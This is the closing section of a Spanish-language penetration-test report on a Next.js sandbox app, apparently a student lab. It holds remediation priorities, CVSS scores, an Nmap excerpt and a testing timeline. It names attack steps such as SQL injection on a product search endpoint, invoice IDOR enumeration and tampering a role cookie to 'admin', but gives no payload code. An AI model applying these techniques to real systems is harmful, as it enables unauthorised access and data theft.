+<ol><li><strong>Confianza en el cliente en arquitecturas Next.js:</strong> el rol se transporta en una cookie manipulable (VULN-02) y la interfaz asume controles que el servidor no aplica. Las rutas de API y Server Actions son endpoints HTTP públicos y deben validar sesión y autorización en cada invocación.</li><li><strong>Ausencia de validación y parametrización de entradas:</strong> la concatenación directa en SQL (VULN-01) y el eco de la consulta (VULN-06) revelan que la entrada del usuario llega sin saneamiento al motor de base de datos.</li><li><strong>Gestión criptográfica y de credenciales deficiente:</strong> MD5 sin sal (VULN-04) y la exposición de <code>password_hash</code> (VULN-05) convierten cualquier fuga en un compromiso total e inmediato.</li><li><strong>Falta de defensa en profundidad:</strong> no hay verificación de autenticación en endpoints sensibles (VULN-03) ni mensajes de error genéricos (VULN-05).</li></ol>
+<h2>10.2 Plan de Remediación Priorizado</h2>
+<table><thead><tr><th style="text-align:center">Prioridad</th><th style="text-align:left">Hallazgo(s) a Mitigar</th><th style="text-align:left">Acción Recomendada</th><th style="text-align:center">Esfuerzo</th><th style="text-align:center">Impacto de Mitigación</th><th style="text-align:center">Plazo Sugerido</th></tr></thead><tbody><tr><td style="text-align:center"><strong>P1 (Inmediata)</strong></td><td style="text-align:left">VULN-01, VULN-03</td><td style="text-align:left">Consultas parametrizadas y verificación obligatoria de autenticación/propiedad en todos los endpoints de API</td><td style="text-align:center">Medio</td><td style="text-align:center">Crítico</td><td style="text-align:center">24 – 72 horas</td></tr><tr><td style="text-align:center"><strong>P1 (Inmediata)</strong></td><td style="text-align:left">VULN-02</td><td style="text-align:left">Derivar el rol desde la sesión del servidor; eliminar la cookie <code>role</code></td><td style="text-align:center">Bajo</td><td style="text-align:center">Crítico</td><td style="text-align:center">24 – 72 horas</td></tr><tr><td style="text-align:center"><strong>P2 (Corto Plazo)</strong></td><td style="text-align:left">VULN-04, VULN-05</td><td style="text-align:left">Migrar a bcrypt/Argon2 + reset de contraseñas; quitar <code>password_hash</code> de respuestas y unificar errores de login</td><td style="text-align:center">Medio</td><td style="text-align:center">Alto</td><td style="text-align:center">1 – 2 semanas</td></tr><tr><td style="text-align:center"><strong>P3 (Mediano Plazo)</strong></td><td style="text-align:left">VULN-06</td><td style="text-align:left">Eliminar salida de depuración; endurecer cabeceras de seguridad (CSP, HSTS, ocultar <code>X-Powered-By</code>)</td><td style="text-align:center">Bajo</td><td style="text-align:center">Medio</td><td style="text-align:center">2 – 4 semanas</td></tr></tbody></table>
+<h2>10.3 Mejoras de Arquitectura</h2>
+<ul><li>Implementar un <strong>middleware de autorización centralizado</strong> en Next.js que valide sesión y rol antes de ejecutar cualquier Server Action o ruta de API.</li><li>Aplicar <strong>mínimo privilegio</strong> al usuario de base de datos del servicio de catálogo (sin acceso a <code>users</code>).</li><li>Incorporar <strong>análisis estático (SAST) y revisión de seguridad</strong> en el pipeline antes de cada despliegue.</li></ul>
+<hr/>
+<div class="page-break"></div>
+<h1>11. Anexos</h1>
+<h2>Anexo A — Glosario de Términos Técnicos</h2>
+<table><thead><tr><th style="text-align:left">Término</th><th style="text-align:left">Definición</th></tr></thead><tbody><tr><td style="text-align:left"><strong>PTES</strong></td><td style="text-align:left"><em>Penetration Testing Execution Standard</em>: estándar metodológico de 7 fases para ejecutar auditorías de seguridad profesionales.</td></tr><tr><td style="text-align:left"><strong>OWASP WSTG v4.2</strong></td><td style="text-align:left"><em>Web Security Testing Guide</em>: guía técnica de OWASP con casos de prueba estandarizados (ej. <code>WSTG-INPV-05</code>, <code>WSTG-ATHZ-04</code>).</td></tr><tr><td style="text-align:left"><strong>OWASP Top 10:2025</strong></td><td style="text-align:left">Clasificación internacional de las 10 categorías de riesgo más críticas en aplicaciones web.</td></tr><tr><td style="text-align:left"><strong>CVSS v3.1</strong></td><td style="text-align:left"><em>Common Vulnerability Scoring System</em>: métrica estándar de 0.0 a 10.0 que cuantifica severidad según vector de ataque e impacto CIA.</td></tr><tr><td style="text-align:left"><strong>CWE</strong></td><td style="text-align:left"><em>Common Weakness Enumeration</em>: catálogo estándar que identifica la causa raíz de una debilidad de software (ej. <code>CWE-89</code>).</td></tr><tr><td style="text-align:left"><strong>SQLi</strong></td><td style="text-align:left">Inyección SQL: vulnerabilidad que permite alterar consultas a la base de datos mediante entrada no parametrizada.</td></tr><tr><td style="text-align:left"><strong>IDOR</strong></td><td style="text-align:left"><em>Insecure Direct Object Reference</em>: acceso no autorizado a registros de otros usuarios cambiando un identificador directo (ej. <code>/api/invoices/1</code>).</td></tr><tr><td style="text-align:left"><strong>RBAC</strong></td><td style="text-align:left"><em>Role-Based Access Control</em>: modelo de control de acceso basado en los roles asignados a cada usuario.</td></tr><tr><td style="text-align:left"><strong>RSC / Server Actions</strong></td><td style="text-align:left"><em>React Server Components</em> y acciones de servidor en Next.js que exponen endpoints HTTP internos (<code>Next-Action</code>).</td></tr><tr><td style="text-align:left"><strong>MD5 sin sal</strong></td><td style="text-align:left">Algoritmo criptográfico obsoleto y rápido, vulnerable a diccionarios y tablas <em>rainbow</em>; inadecuado para contraseñas.</td></tr><tr><td style="text-align:left"><strong>Workaround vs. Permanente</strong></td><td style="text-align:left">Contención temporal rápida para reducir exposición inmediata frente a la eliminación estructural de la causa raíz.</td></tr></tbody></table>
+<h2>Anexo B — Salidas Relevantes de Herramientas</h2>
+<h3>B.1 Extracto de Reconocimiento Nmap (<code>evidencias/tool_outputs/nmap_scan.txt</code>)</h3>
+<pre><code>PORT    STATE SERVICE  VERSION
+80/tcp  open  http     nginx
+443/tcp open  ssl/http nginx
+|_http-title: YogurJS
+| http-headers:
+|   Server: nginx
+|   X-Powered-By: Next.js
+|   Vary: rsc, next-router-state-tree, next-router-prefetch
+| ssl-cert: Subject: commonName=*.iti922.tusandbox.com
+| Issuer: commonName=E8/organizationName=Let&#x27;s Encrypt (ECDSA 256 bits)</code></pre>
+<h3>B.2 Sesión Exportada de OWASP ZAP (<code>evidencias/burp_zap/</code>)</h3>
+<ul><li><strong>Archivos en repositorio:</strong> <code>yogurjs.session</code> (+ <code>.data</code>, <code>.properties</code>, <code>.script</code>), <code>reporte_zap.html</code> e <code>history_zap.har</code>.</li><li><strong>Cobertura interceptada (14 transacciones HTTP):</strong> reconocimiento inicial (<code>/login</code>, <code>/dashboard</code>), eco de consulta y SQLi en <code>/api/products</code> (VULN-06, VULN-01), enumeración de facturas <code>/api/invoices/1</code> (VULN-03), enumeración y fuga de <code>password_hash</code> en <code>/api/login</code> (VULN-05), y comparación de respuesta <code>307</code> vs. <code>200</code> en <code>/users</code> al modificar la cookie <code>role</code> (VULN-02).</li></ul>
+<h2>Anexo C — Desglose de Cálculos CVSS v3.1</h2>
+<table><thead><tr><th style="text-align:center">ID</th><th style="text-align:center">AV</th><th style="text-align:center">AC</th><th style="text-align:center">PR</th><th style="text-align:center">UI</th><th style="text-align:center">S</th><th style="text-align:center">C</th><th style="text-align:center">I</th><th style="text-align:center">A</th><th style="text-align:center">Puntaje</th><th style="text-align:left">Justificación Clave</th></tr></thead><tbody><tr><td style="text-align:center"><strong>VULN-01</strong></td><td style="text-align:center">N</td><td style="text-align:center">L</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center">U</td><td style="text-align:center">H</td><td style="text-align:center">H</td><td style="text-align:center">N</td><td style="text-align:center"><strong>9.1</strong></td><td style="text-align:left">Remoto sin login, acceso completo al esquema <code>yogur</code>; <code>A:N</code> por DoS fuera de alcance.</td></tr><tr><td style="text-align:center"><strong>VULN-02</strong></td><td style="text-align:center">N</td><td style="text-align:center">L</td><td style="text-align:center">L</td><td style="text-align:center">N</td><td style="text-align:center">U</td><td style="text-align:center">H</td><td style="text-align:center">H</td><td style="text-align:center">N</td><td style="text-align:center"><strong>8.1</strong></td><td style="text-align:left">Requiere cuenta mínima (<code>PR:L</code>), eleva a administrador completo en <code>/users</code>.</td></tr><tr><td style="text-align:center"><strong>VULN-03</strong></td><td style="text-align:center">N</td><td style="text-align:center">L</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center">U</td><td style="text-align:center">H</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center"><strong>7.5</strong></td><td style="text-align:left">Remoto sin login; lectura directa de facturas de clientes (<code>C:H</code>, solo lectura).</td></tr><tr><td style="text-align:center"><strong>VULN-04</strong></td><td style="text-align:center">N</td><td style="text-align:center">H</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center">U</td><td style="text-align:center">H</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center"><strong>5.9</strong></td><td style="text-align:left">Requiere obtener previamente los hashes (<code>AC:H</code>); compromete todas las cuentas.</td></tr><tr><td style="text-align:center"><strong>VULN-05</strong></td><td style="text-align:center">N</td><td style="text-align:center">L</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center">U</td><td style="text-align:center">L</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center"><strong>5.3</strong></td><td style="text-align:left">Enumeración sin login + exposición parcial de hash en respuesta autenticada (<code>C:L</code>).</td></tr><tr><td style="text-align:center"><strong>VULN-06</strong></td><td style="text-align:center">N</td><td style="text-align:center">L</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center">U</td><td style="text-align:center">L</td><td style="text-align:center">N</td><td style="text-align:center">N</td><td style="text-align:center"><strong>5.3</strong></td><td style="text-align:left">Divulgación de sentencia SQL interna y estructura de columnas sin autenticación (<code>C:L</code>).</td></tr></tbody></table>
+<h2>Anexo D — Scripts de PoC Reproducibles</h2>
+<ul><li><strong><code>evidencias/poc_scripts/poc_all.sh</code>:</strong> script Bash consolidado de <strong>solo lectura</strong> (no destructivo) que reproduce en orden determinista las 6 vulnerabilidades (VULN-06, VULN-01, VULN-04, VULN-03, VULN-05 y VULN-02) contra <code>https://yogurjs.iti922.tusandbox.com</code>. Salida de referencia guardada en <code>evidencias/tool_outputs/poc_all_output.txt</code>.</li><li><strong><code>evidencias/poc_scripts/login_try.sh</code>:</strong> script auxiliar de verificación de autenticación y cookies de sesión.</li></ul>
+<h2>Anexo E — Resumen Cronológico de la Bitácora (<code>bitacora/lab_notebook.md</code>)</h2>
+<table><thead><tr><th style="text-align:left">Fecha y Hora</th><th style="text-align:left">Fase / WSTG</th><th style="text-align:left">Prueba Ejecutada</th><th style="text-align:left">Resultado</th></tr></thead><tbody><tr><td style="text-align:left"><code>2026-11-30 14:15</code></td><td style="text-align:left">PTES-F1</td><td style="text-align:left">Definición de alcance autorizado y arranque de VM (<code>vagrant up</code>)</td><td style="text-align:left">Completado (<code>HTTP 200</code>)</td></tr><tr><td style="text-align:left"><code>2026-11-30 14:40</code></td><td style="text-align:left">WSTG-INFO-02/08</td><td style="text-align:left">Escaneo Nmap puertos 80/443, TLS Let&#x27;s Encrypt y cabeceras Next.js</td><td style="text-align:left">Completado (<code>nmap_scan.txt</code>)</td></tr><tr><td style="text-align:left"><code>2026-11-30 15:05</code></td><td style="text-align:left">WSTG-INFO-03</td><td style="text-align:left">Verificación de <code>/robots.txt</code>, <code>/sitemap.xml</code> y <code>/.well-known/</code></td><td style="text-align:left">Negativo (sin fuga)</td></tr><tr><td style="text-align:left"><code>2026-11-30 15:15</code></td><td style="text-align:left">WSTG-ATHZ-01</td><td style="text-align:left">Acceso anónimo directo a <code>/dashboard</code> y <code>/users</code> sin cookies</td><td style="text-align:left">Negativo (<code>HTTP 307</code> a <code>/login</code>)</td></tr><tr><td style="text-align:left"><code>2026-11-30 15:20</code></td><td style="text-align:left">WSTG-INFO-05</td><td style="text-align:left">Inspección de bundles <code>/_next/static/chunks/*.js</code></td><td style="text-align:left">Descubiertas rutas <code>/api/*</code> y <code>/users</code></td></tr><tr><td style="text-align:left"><code>2026-11-30 16:05</code></td><td style="text-align:left">WSTG-ERRH-01</td><td style="text-align:left">Prueba de respuesta en <code>/api/products?q=</code></td><td style="text-align:left"><strong>VULNERABLE</strong> (VULN-06)</td></tr><tr><td style="text-align:left"><code>2026-11-30 16:20</code></td><td style="text-align:left">WSTG-INPV-05</td><td style="text-align:left">Prueba de inyección SQL en <code>/api/products?q=</code> (<code>version()</code>, <code>users</code>, <code>clients</code>)</td><td style="text-align:left"><strong>VULNERABLE</strong> (VULN-01)</td></tr><tr><td style="text-align:left"><code>2026-11-30 17:00</code></td><td style="text-align:left">WSTG-CRYP</td><td style="text-align:left">Análisis offline de hashes <code>password_hash</code> (MD5 sin sal)</td><td style="text-align:left"><strong>VULNERABLE</strong> (VULN-04)</td></tr><tr><td style="text-align:left"><code>2026-11-30 17:15</code></td><td style="text-align:left">WSTG-ATHZ-04</td><td style="text-align:left">Enumeración de <code>/api/invoices/{1..5}</code> sin cookies</td><td style="text-align:left"><strong>VULNERABLE</strong> (VULN-03)</td></tr><tr><td style="text-align:left"><code>2026-11-30 17:30</code></td><td style="text-align:left">WSTG-ATHN-03</td><td style="text-align:left">Pruebas de enumeración y respuesta JSON en <code>/api/login</code></td><td style="text-align:left"><strong>VULNERABLE</strong> (VULN-05)</td></tr><tr><td style="text-align:left"><code>2026-11-30 17:45</code></td><td style="text-align:left">WSTG-ATHZ-02/03</td><td style="text-align:left">Sesión <code>viewer</code> + modificación de cookie <code>role=admin</code> hacia <code>/users</code></td><td style="text-align:left"><strong>VULNERABLE</strong> (VULN-02)</td></tr><tr><td style="text-align:left"><code>2026-12-04 20:33</code></td><td style="text-align:left">PTES-F4/F5</td><td style="text-align:left">Reproducción e intercepción de las 6 vulnerabilidades en OWASP ZAP</td><td style="text-align:left">Completado (<code>yogurjs.session</code>)</td></tr></tbody></table>
+<h2>Anexo F — Contribuciones por Integrante</h2>
+<table><thead><tr><th style="text-align:left">Integrante</th><th style="text-align:left">Rol Principal</th><th style="text-align:left">Contribuciones Documentadas (Pruebas, Informes y Git)</th></tr></thead><tbody><tr><td style="text-align:left"><strong>Daniel Saborio</strong></td><td style="text-align:left">Líder Técnico</td><td style="text-align:left">Configuración de entorno Vagrant, reconocimiento (Nmap y bundles JS), verificación y explotación de VULN-01 a VULN-06, desarrollo de <code>poc_all.sh</code>, capturas técnicas y redacción del Informe Técnico.</td></tr><tr><td style="text-align:left"><strong>Alejandro Cordero</strong></td><td style="text-align:left">Líder de Impacto y Negocio</td><td style="text-align:left">Definición de alcance y reglas de engagement, registro de bitácora, captura y exportación de sesión OWASP ZAP, modelado de amenazas, análisis de impacto CIA/negocio (Ley 8968), cálculos CVSS y redacción del Informe Ejecutivo.</td></tr></tbody></table>
 </body>
 </html>
